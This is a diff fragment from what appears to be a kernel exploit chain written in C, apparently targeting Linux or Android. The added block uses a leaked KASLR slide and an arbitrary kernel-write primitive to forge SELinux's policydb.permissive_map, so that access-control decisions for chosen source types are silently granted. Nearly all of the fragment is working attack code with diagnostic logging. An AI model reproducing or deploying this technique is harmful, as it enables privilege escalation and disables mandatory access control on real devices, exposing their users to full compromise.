@@ -10018,6 +10018,68 @@ int main(int argc, char **argv)
                 }
                 fflush(stdout);
             }
+#ifdef GL_CHAIN_ROUTE_A_PERMISSIVE
+            /* A2: forge policydb.permissive_map so every AVC decision whose
+             * source type falls in the forged node's window is granted
+             * (avc_denied() honours avd->flags & AVD_FLAGS_PERMISSIVE).
+             * W1 publishes the node, W2 raises highbit; in between highbit is
+             * still 0, so ebitmap_get_bit() returns 0 early and no reader can
+             * observe a half-built node.  Runs only on the fully successful
+             * Route A chain, before the bootid-restore cleanup and the park. */
+#ifndef GL_LINK_POLICYDB
+#error "GL_CHAIN_ROUTE_A_PERMISSIVE needs -DGL_LINK_POLICYDB=<policydb link address>"
+#endif
+            {
+                uint64_t pdb = GL_LINK_POLICYDB + g_cap_slide;
+                if (!g_cap_slide || (g_cap_slide & 0x1fffffull) ||
+                    pdb < 0xffff000000000000ull) {
+                    printf("[route-a-perm] unusable slide %#llx -> parking\n",
+                           (unsigned long long)g_cap_slide);
+                    fflush(stdout);
+                    gl_park_safe(hwfd, "route-a-perm-slide");
+                }
+                /* highbit must be >= the top type of the window; if the
+                 * captured S page ever had a tiny low32 this would silently
+                 * narrow the effect, so say so in the log. */
+                uint32_t hb = (uint32_t)(g_gl_page.base + GL_PERM_VALUE_OFF);
+                if (hb < (uint32_t)(GL_PERM_STARTBIT + 128))
+                    printf("[route-a-perm] WARN highbit low32=%u < window top %u "
+                           "(permissive effect would be partial)\n",
+                           (unsigned)hb, (unsigned)(GL_PERM_STARTBIT + 128));
+                /* Per-write begin markers: the walk's own lines carry no
+                 * target/value, and the host capture can lose the last line,
+                 * so a merged-run panic would otherwise be unattributable. */
+                printf("[route-a-perm] W1 begin target=%#llx value=%#llx\n",
+                       (unsigned long long)(pdb + 0x1c8),
+                       (unsigned long long)(g_gl_page.base + GL_PERM_NODE_OFF));
+                fflush(stdout);
+                int w1 = gl_write(s1_pair(GL_PAIR_REDIRECT0), g_gl_page.task,
+                                  pdb + 0x1c8,
+                                  g_gl_page.base + GL_PERM_NODE_OFF,
+                                  hwfd, 1);
+                printf("[route-a-perm] W2 begin target=%#llx value=%#llx\n",
+                       (unsigned long long)(pdb + 0x1d0),
+                       (unsigned long long)(g_gl_page.base + GL_PERM_VALUE_OFF));
+                fflush(stdout);
+                int w2 = gl_write(s1_pair(GL_PAIR_REDIRECT1), g_gl_page.task,
+                                  pdb + 0x1d0,
+                                  g_gl_page.base + GL_PERM_VALUE_OFF,
+                                  hwfd, 1);
+                printf("[route-a-perm] pdb=%#llx node=%#llx value=%#llx "
+                       "startbit=%u maps1=%#llx W1=%d W2=%d\n",
+                       (unsigned long long)pdb,
+                       (unsigned long long)(g_gl_page.base + GL_PERM_NODE_OFF),
+                       (unsigned long long)(g_gl_page.base + GL_PERM_VALUE_OFF),
+                       (unsigned)GL_PERM_STARTBIT,
+                       (unsigned long long)GL_PERM_MAPS1, w1, w2);
+                fflush(stdout);
+                if (w1 != 0 || w2 != 0) {
+                    printf("[route-a-perm] write failed -> parking\n");
+                    fflush(stdout);
+                    gl_park_safe(hwfd, "route-a-perm-fail");
+                }
+            }
+#endif
 #if defined(GL_DEVICE_CLEANUP)
             /* G5: random_table[5].data now points at the live child's mm; put
              * it back before anything reads boot_id again, then reboot.  A
